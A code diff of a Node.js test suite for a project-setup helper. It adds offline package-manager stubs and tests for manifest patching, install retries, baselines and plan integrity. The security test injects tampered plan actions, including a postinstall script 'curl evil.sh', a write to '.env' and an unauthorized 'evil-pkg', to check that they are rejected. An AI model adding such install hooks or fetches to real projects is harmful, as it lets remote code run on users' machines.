@@ -66,9 +66,10 @@ function makeWorkspace(t) {
   return workspace;
 }
 
-function helper(workspace, args, { expect } = {}) {
+function helper(workspace, args, { expect, env = undefined } = {}) {
   const child = spawnSync(process.execPath, [path.join(workspace.skill, 'scripts', 'setup_helper.mjs'), ...args], {
     cwd: workspace.root,
+    env,
     encoding: 'utf8',
     timeout: 60000,
     windowsHide: true
@@ -2078,21 +2079,25 @@ function snapshotBaseline(ws, planned, tag) {
   return baseline;
 }
 
-function execute(ws, planFile, planned, { baseline = null } = {}) {
+function execute(ws, planFile, planned, { baseline = null, executionOut = null, env = undefined, expect = EXIT.OK } = {}) {
   const args = ['execute', '--cwd', ws.repo, '--plan', planFile, '--approved-fp', planned.planFp];
   if (baseline) args.push('--baseline', baseline);
-  const result = helper(ws, args, { expect: EXIT.OK });
-  return JSON.parse(result.stdout.trim().split(/\r?\n/).at(-1));
+  if (executionOut) args.push('--execution-out', executionOut);
+  const result = helper(ws, args, { expect, env });
+  return expect === EXIT.OK ? JSON.parse(result.stdout.trim().split(/\r?\n/).at(-1)) : result;
 }
 
 /** 运行 verify；默认把结果写到文件再读回，断言的是文件内容而不是标准输出。 */
-function verify(ws, planFile, { baseline = null, hookRun = null, out = path.join(ws.out, `result-${Math.random().toString(36).slice(2)}.json`), expect = EXIT.OK } = {}) {
+function verify(ws, planFile, { baseline = null, execution = null, hookRun = null, env = undefined, out = path.join(ws.out, `result-${Math.random().toString(36).slice(2)}.json`), expect = EXIT.OK } = {}) {
   const args = ['verify', '--cwd', ws.repo, '--plan', planFile];
   if (baseline) args.push('--baseline', baseline);
+  if (execution) args.push('--execution', execution);
   if (hookRun) args.push('--hook-run', hookRun);
   if (out) args.push('--out', out);
-  const result = helper(ws, args, { expect });
-  return { result, report: out ? readJson(out) : JSON.parse(result.stdout) };
+  const result = helper(ws, args, { expect, env });
+  const report = out ? (fs.existsSync(out) ? readJson(out) : null) : JSON.parse(result.stdout);
+  if (out && expect === EXIT.OK && !report) throw new Error(`verify 退出 0 但未写出结果文件：${out}`);
+  return { result, report };
 }
 
 const hooksPathActionOf = (planned) => planned.actions.find((a) => a.action === 'git-config-set');
@@ -2767,4 +2772,449 @@ test('Git 调用失败保留诊断并记未验证，不冒充已观察到的门�
     unverified: 1,
     notRun: 0
   });
+});
+
+// ---------------------------------------------------------------------------
+// #113 迁移第 5 项（Step 5.1–5.4）：manifest 补齐、批量安装、可调用核验、只读基线与条件分支
+// ---------------------------------------------------------------------------
+
+function makeDeclarativeWorkspace(t, { pkg = undefined, pyproject = undefined, preset = {}, judgments = [], extraSetup = {} } = {}) {
+  const ws = makeSetupWorkspace(t, { scripts: {}, judgments, setup: { preset, ...extraSetup } });
+  const pkgPath = path.join(ws.repo, 'package.json');
+  if (pkg === null) {
+    fs.rmSync(pkgPath, { force: true });
+  } else if (pkg !== undefined) {
+    fs.writeFileSync(pkgPath, `${JSON.stringify(pkg, null, 2)}\n`, 'utf8');
+  }
+  if (typeof pyproject === 'string') {
+    fs.writeFileSync(path.join(ws.repo, 'pyproject.toml'), pyproject, 'utf8');
+  }
+  return ws;
+}
+
+function makeOfflineStubs(dir, config = {}) {
+  fs.mkdirSync(dir, { recursive: true });
+  fs.writeFileSync(path.join(dir, 'config.json'), `${JSON.stringify(config, null, 2)}\n`, 'utf8');
+  fs.writeFileSync(path.join(dir, 'calls.jsonl'), '', 'utf8');
+  const runnerPath = path.join(dir, 'stub-runner.mjs');
+  const runner = `import fs from 'node:fs';
+import path from 'node:path';
+import { fileURLToPath } from 'node:url';
+
+const bin = process.argv[2];
+const argv = process.argv.slice(3);
+const cwd = fs.realpathSync.native(process.cwd());
+const dir = path.dirname(fileURLToPath(import.meta.url));
+const cfg = JSON.parse(fs.readFileSync(path.join(dir, 'config.json'), 'utf8'));
+const callsPath = path.join(dir, 'calls.jsonl');
+const prevCalls = fs.readFileSync(callsPath, 'utf8').trim().split(/\\r?\\n/).filter(Boolean).map((l) => JSON.parse(l));
+fs.appendFileSync(callsPath, JSON.stringify({ bin, argv, cwd }) + '\\n', 'utf8');
+
+if ((bin === 'pnpm' || bin === 'uv') && argv[0] === 'add') {
+  const addCount = prevCalls.filter((c) => c.bin === bin && c.argv[0] === 'add').length + 1;
+  const failLimit = cfg.failInstallTimes ?? (cfg.failInstall ? Infinity : 0);
+  if (addCount <= failLimit) {
+    if (cfg.partialWrite !== false) {
+      fs.writeFileSync(path.join(cwd, bin === 'pnpm' ? 'pnpm-lock.yaml' : 'uv.lock'), '# partial\\n', 'utf8');
+    }
+    console.error('simulated install failure #' + addCount);
+    process.exit(1);
+  }
+  if (bin === 'pnpm' && fs.existsSync(path.join(cwd, 'package.json'))) {
+    const manifest = JSON.parse(fs.readFileSync(path.join(cwd, 'package.json'), 'utf8'));
+    manifest.devDependencies = manifest.devDependencies || {};
+    for (const arg of argv.slice(1)) {
+      if (arg.startsWith('-')) continue;
+      const idx = arg.lastIndexOf('@');
+      manifest.devDependencies[idx > 0 ? arg.slice(0, idx) : arg] = idx > 0 ? arg.slice(idx + 1) : '*';
+    }
+    fs.writeFileSync(path.join(cwd, 'package.json'), JSON.stringify(manifest, null, 2) + '\\n', 'utf8');
+    fs.writeFileSync(path.join(cwd, 'pnpm-lock.yaml'), 'lockfileVersion: "9.0"\\n', 'utf8');
+  } else if (bin === 'uv') {
+    fs.writeFileSync(path.join(cwd, 'uv.lock'), 'version = 1\\n', 'utf8');
+  }
+  process.exit(0);
+}
+
+if (bin === 'pnpm' && argv[0] === 'exec' && argv[2] === '--version') {
+  if ((cfg.failCallableTools || []).includes(argv[1])) process.exit(1);
+  console.log(argv[1] + ' 0.0.0-stub');
+  process.exit(0);
+}
+
+if (bin === 'uv' && argv[0] === 'run' && argv[1] === '--no-sync' && argv[3] === '--version') {
+  if ((cfg.failCallableTools || []).includes(argv[2])) process.exit(1);
+  console.log(argv[2] + ' 0.0.0-stub');
+  process.exit(0);
+}
+
+if (bin === 'pnpm' && argv[0] === 'run') {
+  const slot = argv[1];
+  if (slot === 'test' && cfg.vitestNoTests) {
+    console.log('No test files found, exiting with code 1');
+    process.exit(1);
+  }
+  if ((cfg.failBaselineSlots || []).includes(slot)) {
+    console.error('baseline error on ' + slot);
+    process.exit(1);
+  }
+  console.log('[' + slot + '] passed');
+  process.exit(0);
+}
+
+if (bin === 'uv' && argv[0] === 'run' && argv[1] === '--no-sync') {
+  const tool = argv[2];
+  if (tool === 'pytest' && cfg.pytestExit5) {
+    console.log('collected 0 items');
+    process.exit(5);
+  }
+  if ((cfg.failBaselineSlots || []).includes(tool)) {
+    console.error('uv baseline error on ' + tool);
+    process.exit(1);
+  }
+  console.log('[' + tool + '] passed');
+  process.exit(0);
+}
+
+process.exit(2);
+`;
+  fs.writeFileSync(runnerPath, runner, 'utf8');
+  const nodeSh = process.execPath.replaceAll('\\', '/');
+  const runnerSh = runnerPath.replaceAll('\\', '/');
+  for (const bin of ['pnpm', 'uv']) {
+    fs.writeFileSync(path.join(dir, `${bin}.cmd`), `@echo off\r\n"${process.execPath}" "${runnerPath}" "${bin}" %*\r\n`, 'utf8');
+    const sh = path.join(dir, bin);
+    fs.writeFileSync(sh, `#!/bin/sh\nexec "${nodeSh}" "${runnerSh}" "${bin}" "$@"\n`, 'utf8');
+    if (!IS_WINDOWS) fs.chmodSync(sh, 0o755);
+  }
+  const env = { ...process.env };
+  const nextPath = `${dir}${path.delimiter}${env.PATH ?? env.Path ?? ''}`;
+  env.PATH = nextPath;
+  if (Object.hasOwn(env, 'Path')) env.Path = nextPath;
+  return { dir, env };
+}
+
+const readCalls = (dir) => {
+  const raw = fs.readFileSync(path.join(dir, 'calls.jsonl'), 'utf8').trim();
+  return raw ? raw.split(/\r?\n/).map((line) => JSON.parse(line)) : [];
+};
+
+const ALL_ACCEPT = { format: 'accept', lint: 'accept', type: 'accept', test: 'accept' };
+
+test('Step 5.1：TS/Python 新仓初始化保留动态目录且双 tsconfig 合规，已有清单保留用户字段并拦截包管理器冲突', (t) => {
+  // 1. TS newProject=true + src/tests 目录探测
+  const tsNew = makeDeclarativeWorkspace(t, {
+    pkg: null,
+    preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: true, installPolicy: 'run', testBaseline: 'run', slots: ALL_ACCEPT }
+  });
+  fs.mkdirSync(path.join(tsNew.repo, 'src'), { recursive: true });
+  fs.mkdirSync(path.join(tsNew.repo, 'tests'), { recursive: true });
+  fs.writeFileSync(path.join(tsNew.repo, 'src', 'index.ts'), 'export const x = 1;\n');
+  fs.writeFileSync(path.join(tsNew.repo, 'tests', 'index.test.ts'), 'export {};\n');
+  const tsPlan = planNamed(tsNew, scan(tsNew, { withJudgments: false }).file, 'ts-new-plan.json');
+  const pkgInit = tsPlan.plan.actions.find((a) => a.action === 'manifest-init' && a.path === 'package.json');
+  assert.equal(pkgInit.effect, 'create');
+  const pkgCreated = JSON.parse(pkgInit.content);
+  assert.equal(pkgCreated.packageManager, 'pnpm@12.3.4');
+  assert.equal(pkgCreated.scripts.format, 'biome format src tests');
+  assert.equal(pkgCreated.scripts.lint, 'biome lint src tests');
+  assert.equal(pkgCreated.scripts.build, 'tsc -p tsconfig.build.json');
+  const tscInit = JSON.parse(tsPlan.plan.actions.find((a) => a.path === 'tsconfig.json').content);
+  assert.deepEqual(tscInit.include, ['src/**/*', 'tests/**/*']);
+  const tscBuildInit = JSON.parse(tsPlan.plan.actions.find((a) => a.path === 'tsconfig.build.json').content);
+  assert.equal(tscBuildInit.extends, './tsconfig.json');
+
+  const stubs = makeOfflineStubs(path.join(tsNew.out, 'stubs'));
+  const execOut = path.join(tsNew.out, 'ts-exec.json');
+  const base = snapshotBaseline(tsNew, tsPlan.plan, 'ts-new');
+  const execRes = execute(tsNew, tsPlan.file, tsPlan.plan, { baseline: base, executionOut: execOut, env: stubs.env });
+  assert.equal(execRes.status, 'applied');
+  const calls = readCalls(stubs.dir);
+  const addCall = calls.find((c) => c.bin === 'pnpm' && c.argv[0] === 'add');
+  assert.ok(addCall.argv.includes('@types/node@^24.0.0'), 'Windows/POSIX 下 @types/node@^24.0.0 的 ^ 须原样透传');
+  const verRes = verify(tsNew, tsPlan.file, { baseline: base, execution: execOut });
+  assert.equal(verRes.report.outcome, 'partial');
+
+  // 对同一 pass-1 plan.json 幂等重放 execute：不修改文件、不再次调用工具
+  const callsBeforeReplay = readCalls(stubs.dir).length;
+  const replay = execute(tsNew, tsPlan.file, tsPlan.plan, { baseline: base, env: stubs.env });
+  assert.equal(replay.status, 'applied');
+  assert.equal(readCalls(stubs.dir).length, callsBeforeReplay, '幂等重放不应再触发外部命令');
+
+  // 新建 scan + readback + plan --readback：render 输出空串、execute 零工具调用、verify 为 noop
+  const rb2 = path.join(tsNew.out, 'rb2.json');
+  helper(tsNew, ['readback', '--cwd', tsNew.repo, '--out', rb2], { expect: EXIT.OK });
+  const plan2 = plan(tsNew, scan(tsNew, { withJudgments: false }).file, { readbackFile: rb2 });
+  assert.equal(helper(tsNew, ['render', '--plan', plan2.file], { expect: EXIT.OK }).stdout, '');
+  const callsBefore2 = readCalls(stubs.dir).length;
+  execute(tsNew, plan2.file, plan2.plan, { env: stubs.env });
+  assert.equal(readCalls(stubs.dir).length, callsBefore2);
+
+  // 2. Python newProject=true 创建最小 pyproject.toml
+  const pyNew = makeDeclarativeWorkspace(t, {
+    pkg: null,
+    preset: { mode: 'declarative', id: 'python-uv-ruff', newProject: true, installPolicy: 'run', testBaseline: 'run', slots: ALL_ACCEPT }
+  });
+  const pyPlan = planNamed(pyNew, scan(pyNew, { withJudgments: false }).file, 'py-plan.json');
+  const pyInit = pyPlan.plan.actions.find((a) => a.action === 'manifest-init' && a.path === 'pyproject.toml');
+  assert.equal(pyInit.effect, 'create');
+  assert.match(pyInit.content, /^\[project\]/m);
+
+  // 3. 已有 package.json 补缺保留既有字段，且非 pnpm/uv 锁文件或包管理器冲突直接阻断
+  const existingUser = makeDeclarativeWorkspace(t, {
+    pkg: { name: 'custom-app', version: '2.3.4', scripts: { dev: 'vite', test: 'vitest run' } },
+    judgments: [],
+    preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: false, installPolicy: 'no-install', testBaseline: 'not-run', slots: ALL_ACCEPT }
+  });
+  const patchPlan = planNamed(existingUser, scan(existingUser, { withJudgments: false }).file, 'patch.json');
+  const pkgPatch = patchPlan.plan.actions.find((a) => a.action === 'manifest-patch' && a.path === 'package.json');
+  assert.equal(pkgPatch.effect, 'patch');
+  assert.equal(Object.hasOwn(pkgPatch.additions.scripts, 'test'), false, '已有 test 脚本不得覆写');
+  assert.equal(Object.hasOwn(pkgPatch.additions.scripts, 'dev'), false);
+
+  const conflictYarn = makeDeclarativeWorkspace(t, {
+    pkg: { name: 'yarn-app', scripts: {} },
+    preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: false, installPolicy: 'run', testBaseline: 'run', slots: ALL_ACCEPT }
+  });
+  fs.writeFileSync(path.join(conflictYarn.repo, 'yarn.lock'), '# yarn\n');
+  const yarnRes = plan(conflictYarn, scan(conflictYarn, { withJudgments: false }).file, { expect: EXIT.ERROR });
+  assert.match(yarnRes.result.stderr, /MANIFEST_MANAGER_CONFLICT/);
+
+  const conflictPoetry = makeDeclarativeWorkspace(t, {
+    pkg: null,
+    pyproject: '[project]\nname = "poetry-app"\n',
+    preset: { mode: 'declarative', id: 'python-uv-ruff', newProject: false, installPolicy: 'run', testBaseline: 'run', slots: ALL_ACCEPT }
+  });
+  fs.writeFileSync(path.join(conflictPoetry.repo, 'poetry.lock'), '# poetry\n');
+  const poetryRes = plan(conflictPoetry, scan(conflictPoetry, { withJudgments: false }).file, { expect: EXIT.ERROR });
+  assert.match(poetryRes.result.stderr, /MANIFEST_MANAGER_CONFLICT/);
+
+  // 4. 父目录 pnpm-workspace.yaml 或冲突 verifyDepsBeforeRun 自动进 paused，绝不越界覆盖
+  const wsParent = makeBareWorkspace(t);
+  fs.writeFileSync(path.join(wsParent.root, 'pnpm-workspace.yaml'), 'packages:\n  - "repo"\n');
+  fs.writeFileSync(path.join(wsParent.repo, 'package.json'), '{"name":"sub","private":true,"type":"module"}\n');
+  const childAnswers = path.join(wsParent.out, 'answers.json');
+  fs.writeFileSync(childAnswers, JSON.stringify({
+    schema: 'lazypack-answers/1',
+    origin: 'interactive',
+    answers: { setup: { residentEntry: 'AGENTS.md', retention: null, preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: false, installPolicy: 'run', testBaseline: 'run', slots: ALL_ACCEPT } } },
+    rulings: []
+  }));
+  const childFacts = path.join(wsParent.out, 'facts.json');
+  helper(wsParent, ['scan', '--cwd', wsParent.repo, '--out', childFacts], { expect: EXIT.OK });
+  const childPlan = path.join(wsParent.out, 'child-plan.json');
+  helper(wsParent, ['plan', '--cwd', wsParent.repo, '--facts', childFacts, '--answers', childAnswers, '--out', childPlan], { expect: EXIT.OK });
+  assert.ok(readJson(childPlan).paused.some((p) => p.path === 'pnpm-workspace.yaml' && p.state === 'parent-workspace'));
+});
+
+test('Step 5.2：部分采纳去重安装、全拒绝零安装、一次重试恢复与失败不宣称完全回滚', (t) => {
+  // 部分采纳：仅 format + lint（均归 biome）→ 只装 1 个包 @biomejs/biome@2.5.12，拒绝槽记 missing:preset:declined
+  const partialWs = makeDeclarativeWorkspace(t, {
+    pkg: { name: 'partial', version: '1.0.0', private: true, type: 'module' },
+    preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: false, installPolicy: 'run', testBaseline: 'run', slots: { format: 'accept', lint: 'accept', type: 'decline', test: 'decline' } }
+  });
+  const partialPlan = planNamed(partialWs, scan(partialWs, { withJudgments: false }).file, 'partial.json');
+  const pkgPatch = partialPlan.plan.actions.find((a) => a.action === 'manifest-patch' && a.path === 'package.json');
+  assert.deepEqual(Object.keys(pkgPatch.additions.scripts).sort(), ['format', 'format:fix', 'lint', 'lint:fix']);
+  const stubs1 = makeOfflineStubs(path.join(partialWs.out, 'stubs1'));
+  const exec1 = execute(partialWs, partialPlan.file, partialPlan.plan, { env: stubs1.env });
+  const calls1 = readCalls(stubs1.dir);
+  assert.deepEqual(calls1.find((c) => c.argv[0] === 'add').argv, ['add', '-D', '@biomejs/biome@2.5.12']);
+  assert.equal(calls1.filter((c) => c.argv[0] === 'exec').length, 1, 'biome 去重后只做一次可调用核验');
+  assert.equal(exec1.resolvedSlots.type.provenance, 'missing:preset:declined');
+  assert.equal(exec1.resolvedSlots.test.provenance, 'missing:preset:declined');
+
+  // 重试 1 次成功（failInstallTimes: 1 → attempts: 2, status: installed）
+  const retryWs = makeDeclarativeWorkspace(t, {
+    pkg: { name: 'retry-ok', version: '1.0.0', private: true, type: 'module' },
+    preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: false, installPolicy: 'run', testBaseline: 'run', slots: ALL_ACCEPT }
+  });
+  const retryPlan = planNamed(retryWs, scan(retryWs, { withJudgments: false }).file, 'retry.json');
+  const stubsRetry = makeOfflineStubs(path.join(retryWs.out, 'stubs'), { failInstallTimes: 1 });
+  const execRetry = execute(retryWs, retryPlan.file, retryPlan.plan, { env: stubsRetry.env });
+  assert.equal(execRetry.provision.install.attempts, 2);
+  assert.equal(execRetry.provision.install.status, 'installed');
+  assert.equal(verify(retryWs, retryPlan.file, { baseline: execRetry.baselinePath, execution: execRetry.executionPath }).report.outcome, 'partial');
+
+  // 2 次均失败 → 统一归因 install-failed + residualFiles + rollbackClaim=false + partialWritePossible=true
+  const failWs = makeDeclarativeWorkspace(t, {
+    pkg: { name: 'install-fail', version: '1.0.0', private: true, type: 'module' },
+    preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: false, installPolicy: 'run', testBaseline: 'run', slots: ALL_ACCEPT }
+  });
+  const failPlan = planNamed(failWs, scan(failWs, { withJudgments: false }).file, 'fail.json');
+  const stubsFail = makeOfflineStubs(path.join(failWs.out, 'stubs'), { failInstallTimes: 9, partialWrite: true });
+  const execFail = execute(failWs, failPlan.file, failPlan.plan, { env: stubsFail.env });
+  assert.equal(execFail.degraded, true);
+  assert.equal(execFail.provision.install.attempts, 2);
+  assert.equal(execFail.provision.install.status, 'failed');
+  assert.equal(execFail.provision.install.rollbackClaim, false);
+  assert.equal(execFail.provision.install.partialWritePossible, true);
+  assert.ok(execFail.provision.install.residualFiles.includes('pnpm-lock.yaml'));
+  assert.equal(verify(failWs, failPlan.file, { baseline: execFail.baselinePath, execution: execFail.executionPath, expect: EXIT.ERROR }).report.outcome, 'blocked');
+
+  // 全拒绝分支：无 manifest、dep-install、callable、baseline、Hook 与生效动作
+  const declineWs = makeDeclarativeWorkspace(t, {
+    pkg: { name: 'all-decline', version: '1.0.0', private: true, type: 'module' },
+    preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: false, installPolicy: 'run', testBaseline: 'run', slots: { format: 'decline', lint: 'decline', type: 'decline', test: 'decline' } }
+  });
+  const declinePlan = planNamed(declineWs, scan(declineWs, { withJudgments: false }).file, 'decline.json');
+  assert.equal(declinePlan.plan.actions.some((a) => ['manifest-init', 'manifest-patch', 'dep-install', 'callable-check', 'baseline-check', 'git-config-set'].includes(a.action)), false);
+});
+
+test('Step 5.3 & Step 5.4：单工具可调用失败精准隔离、pytest 退出 5 与 vitest 零测试 not-ready 不降级 wired、not-run 与 postManifestFactsFp', (t) => {
+  // Step 5.3：dep-install 成功，仅 tsc --version 失败 → type 为 install-failed，format/lint/test 保持 wired
+  const callFailWs = makeDeclarativeWorkspace(t, {
+    pkg: { name: 'call-fail', version: '1.0.0', private: true, type: 'module' },
+    preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: false, installPolicy: 'run', testBaseline: 'run', slots: ALL_ACCEPT }
+  });
+  const callPlan = planNamed(callFailWs, scan(callFailWs, { withJudgments: false }).file, 'call-fail.json');
+  const callStubs = makeOfflineStubs(path.join(callFailWs.out, 'stubs'), { failCallableTools: ['tsc'] });
+  const callExec = execute(callFailWs, callPlan.file, callPlan.plan, { env: callStubs.env });
+  assert.equal(callExec.resolvedSlots.format.state, 'wired');
+  assert.equal(callExec.resolvedSlots.lint.state, 'wired');
+  assert.equal(callExec.resolvedSlots.test.state, 'wired');
+  assert.equal(callExec.resolvedSlots.type.state, 'install-failed');
+  assert.equal(callExec.provision.baseline.type.status, 'not-run');
+  const callVer = verify(callFailWs, callPlan.file, { baseline: callExec.baselinePath, execution: callExec.executionPath, expect: EXIT.ERROR });
+  assert.equal(callVer.report.outcome, 'blocked');
+
+  // Step 5.4：TS vitest 零用例（summaryTag: not-ready）、lint 基线失败不阻断 verify、testBaseline=not-run 跳过测试
+  const tsBaseWs = makeDeclarativeWorkspace(t, {
+    pkg: { name: 'ts-baseline', version: '1.0.0', private: true, type: 'module' },
+    preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: false, installPolicy: 'run', testBaseline: 'run', slots: ALL_ACCEPT }
+  });
+  const tsBasePlan = planNamed(tsBaseWs, scan(tsBaseWs, { withJudgments: false }).file, 'ts-base.json');
+  const tsBaseStubs = makeOfflineStubs(path.join(tsBaseWs.out, 'stubs'), { vitestNoTests: true, failBaselineSlots: ['lint'] });
+  const tsBaseExec = execute(tsBaseWs, tsBasePlan.file, tsBasePlan.plan, { env: tsBaseStubs.env });
+  assert.equal(tsBaseExec.provision.baseline.test.status, 'failed (ExitCode 1: no test files found)');
+  assert.equal(tsBaseExec.provision.baseline.test.summaryTag, 'not-ready');
+  assert.equal(tsBaseExec.provision.baseline.lint.status, 'failed');
+  assert.equal(tsBaseExec.resolvedSlots.test.state, 'wired', 'not-ready 不得作为 Hook 门禁状态');
+  assert.equal(tsBaseExec.resolvedSlots.lint.state, 'wired', '门禁基线检查失败不得将已接线槽改回 install-failed');
+  const tsBaseVer = verify(tsBaseWs, tsBasePlan.file, { baseline: tsBaseExec.baselinePath, execution: tsBaseExec.executionPath, expect: EXIT.OK });
+  assert.equal(tsBaseVer.report.outcome, 'partial');
+  assert.equal(tsBaseVer.report.slots.find((s) => s.slot === 'test').baseline.summaryTag, 'not-ready');
+
+  // testBaseline=not-run 不执行 vitest 基线，且授权 --hook-run authorized 在 manifest-patch 后用 postManifestFactsFp 通过
+  const pyBaseWs = makeDeclarativeWorkspace(t, {
+    pkg: null,
+    pyproject: '[project]\nname = "py-base"\nversion = "0.1.0"\nrequires-python = ">=3.12"\n',
+    preset: { mode: 'declarative', id: 'python-uv-ruff', newProject: false, installPolicy: 'run', testBaseline: 'not-run', slots: ALL_ACCEPT }
+  });
+  const pyBasePlan = planNamed(pyBaseWs, scan(pyBaseWs, { withJudgments: false }).file, 'py-notrun.json');
+  const pyBaseStubs = makeOfflineStubs(path.join(pyBaseWs.out, 'stubs'));
+  const pyBaseExec = execute(pyBaseWs, pyBasePlan.file, pyBasePlan.plan, { env: pyBaseStubs.env });
+  assert.equal(pyBaseExec.provision.baseline.test.status, 'not-run');
+  assert.equal(readCalls(pyBaseStubs.dir).some((c) => c.bin === 'uv' && c.argv[2] === 'pytest' && c.argv[3] !== '--version'), false);
+
+  // Python pytest 退出码 5
+  const pyExit5Ws = makeDeclarativeWorkspace(t, {
+    pkg: null,
+    pyproject: '[project]\nname = "py-exit5"\nversion = "0.1.0"\nrequires-python = ">=3.12"\n',
+    preset: { mode: 'declarative', id: 'python-uv-ruff', newProject: false, installPolicy: 'run', testBaseline: 'run', slots: ALL_ACCEPT }
+  });
+  const py5Plan = planNamed(pyExit5Ws, scan(pyExit5Ws, { withJudgments: false }).file, 'py5.json');
+  const py5Stubs = makeOfflineStubs(path.join(pyExit5Ws.out, 'stubs'), { pytestExit5: true });
+  const py5Exec = execute(pyExit5Ws, py5Plan.file, py5Plan.plan, { env: py5Stubs.env });
+  assert.equal(py5Exec.provision.baseline.test.status, 'failed (no tests collected)');
+  assert.equal(py5Exec.resolvedSlots.test.state, 'wired');
+  assert.equal(verify(pyExit5Ws, py5Plan.file, { baseline: py5Exec.baselinePath, execution: py5Exec.executionPath, expect: EXIT.OK }).report.outcome, 'partial');
+
+  // --hook-run authorized 结合 postManifestFactsFp（先通过合法授权实跑 → done，再测 package.json 篡改 → TARGET_FACTS_DRIFT_BLOCKED）
+  const authWs = makeDeclarativeWorkspace(t, {
+    pkg: { name: 'auth-post', version: '1.0.0', private: true, type: 'module' },
+    preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: false, installPolicy: 'run', testBaseline: 'run', slots: ALL_ACCEPT }
+  });
+  const authPlan = planNamed(authWs, scan(authWs, { withJudgments: false }).file, 'auth.json');
+  assert.ok(authPlan.plan.postManifestFactsFp, 'manifest-patch 应生成 postManifestFactsFp');
+  const authStubs = makeOfflineStubs(path.join(authWs.out, 'stubs'));
+  const authExec = execute(authWs, authPlan.file, authPlan.plan, { env: authStubs.env });
+  const authPass = verify(authWs, authPlan.file, { baseline: authExec.baselinePath, execution: authExec.executionPath, hookRun: 'authorized', env: authStubs.env, expect: EXIT.OK });
+  assert.equal(authPass.report.outcome, 'done', `postManifestFactsFp 匹配时 --hook-run authorized 应得 done：${JSON.stringify(authPass.report.checks)}`);
+  assert.equal(checkOf(authPass.report, 'hook-runtime').status, 'passed');
+
+  const pkgPath = path.join(authWs.repo, 'package.json');
+  const patchedPkg = JSON.parse(fs.readFileSync(pkgPath, 'utf8'));
+  patchedPkg.scripts.format = 'echo tampered';
+  fs.writeFileSync(pkgPath, `${JSON.stringify(patchedPkg, null, 2)}\n`);
+  const driftVer = verify(authWs, authPlan.file, { baseline: authExec.baselinePath, execution: authExec.executionPath, hookRun: 'authorized', expect: EXIT.ERROR });
+  assert.equal(checkOf(driftVer.report, 'hook-runtime').code, 'TARGET_FACTS_DRIFT_BLOCKED');
+});
+
+test('Step 5.1–5.4 安全防线：计划动作篡改、越序、伪造 execution 与单一事实源加载校验', async (t) => {
+  const ws = makeDeclarativeWorkspace(t, {
+    pkg: { name: 'sec', version: '1.0.0', private: true, type: 'module' },
+    preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: false, installPolicy: 'run', testBaseline: 'run', slots: ALL_ACCEPT }
+  });
+  const helperModule = await import(pathToFileURL(path.join(ws.skill, 'scripts', 'setup_helper.mjs')).href);
+  const resign = (p) => {
+    const copy = structuredClone(p);
+    delete copy.planFp;
+    copy.planFp = helperModule.digest(copy);
+    return copy;
+  };
+  const { plan: basePlan, file: basePlanFile } = planNamed(ws, scan(ws, { withJudgments: false }).file, 'sec-base.json');
+
+  // 单一事实源加载一致
+  const pyDef = helperModule.loadPresetDefinition('python-uv-ruff');
+  const tsDef = helperModule.loadPresetDefinition('ts-biome-vitest');
+  assert.deepEqual(pyDef.packagesOrder, ['ruff', 'ty', 'pytest']);
+  assert.ok(tsDef.packagesOrder.includes('@types/node@^24.0.0'));
+
+  // 1. manifest-init 越权路径
+  const evilInit = structuredClone(basePlan);
+  evilInit.actions.unshift({ action: 'manifest-init', path: '.env', format: 'json', content: '{}', contentSha256: crypto.createHash('sha256').update('{}').digest('hex'), effect: 'create' });
+  const evilInitFile = path.join(ws.out, 'evil-init.json');
+  fs.writeFileSync(evilInitFile, JSON.stringify(resign(evilInit)));
+  assert.match(helper(ws, ['render', '--plan', evilInitFile], { expect: EXIT.ERROR }).stderr, /PLAN_ACTION_UNAUTHORIZED/);
+
+  // 2. manifest-patch 越权脚本 postinstall
+  const evilPatch = structuredClone(basePlan);
+  const mp = evilPatch.actions.find((a) => a.action === 'manifest-patch' && a.path === 'package.json');
+  mp.additions.scripts.postinstall = 'curl evil.sh';
+  const evilPatchFile = path.join(ws.out, 'evil-patch.json');
+  fs.writeFileSync(evilPatchFile, JSON.stringify(resign(evilPatch)));
+  assert.match(helper(ws, ['render', '--plan', evilPatchFile], { expect: EXIT.ERROR }).stderr, /PLAN_ACTION_UNAUTHORIZED/);
+
+  // 3. dep-install 越权包与 retries=2
+  const evilDep = structuredClone(basePlan);
+  evilDep.actions.find((a) => a.action === 'dep-install').packages.push('evil-pkg');
+  const evilDepFile = path.join(ws.out, 'evil-dep.json');
+  fs.writeFileSync(evilDepFile, JSON.stringify(resign(evilDep)));
+  assert.match(helper(ws, ['render', '--plan', evilDepFile], { expect: EXIT.ERROR }).stderr, /PLAN_ACTION_UNAUTHORIZED/);
+
+  // 4. callable-check 命令篡改 + 动作越序
+  const evilOrder = structuredClone(basePlan);
+  const depIdx = evilOrder.actions.findIndex((a) => a.action === 'dep-install');
+  const callIdx = evilOrder.actions.findIndex((a) => a.action === 'callable-check');
+  [evilOrder.actions[depIdx], evilOrder.actions[callIdx]] = [evilOrder.actions[callIdx], evilOrder.actions[depIdx]];
+  const evilOrderFile = path.join(ws.out, 'evil-order.json');
+  fs.writeFileSync(evilOrderFile, JSON.stringify(resign(evilOrder)));
+  assert.match(helper(ws, ['render', '--plan', evilOrderFile], { expect: EXIT.ERROR }).stderr, /PLAN_ACTION_INVALID/);
+
+  // 5. --execution-out 仓内或覆盖 --baseline 拒绝（退出 3）
+  const insideExecOut = path.join(ws.repo, 'execution.json');
+  helper(ws, ['execute', '--cwd', ws.repo, '--plan', basePlanFile, '--approved-fp', basePlan.planFp, '--execution-out', insideExecOut], { expect: EXIT.UNSAFE });
+  const baseFile = snapshotBaseline(ws, basePlan, 'collide');
+  helper(ws, ['execute', '--cwd', ws.repo, '--plan', basePlanFile, '--approved-fp', basePlan.planFp, '--baseline', baseFile, '--execution-out', baseFile], { expect: EXIT.UNSAFE });
+
+  // 6. 伪造 --execution（dep-install failed 但 resolvedSlots 或 callable.ok 宣称 wired）→ EXECUTION_DRIFT_BLOCKED
+  const stubs = makeOfflineStubs(path.join(ws.out, 'stubs'), { failInstall: true });
+  const realExecOut = path.join(ws.out, 'real-exec.json');
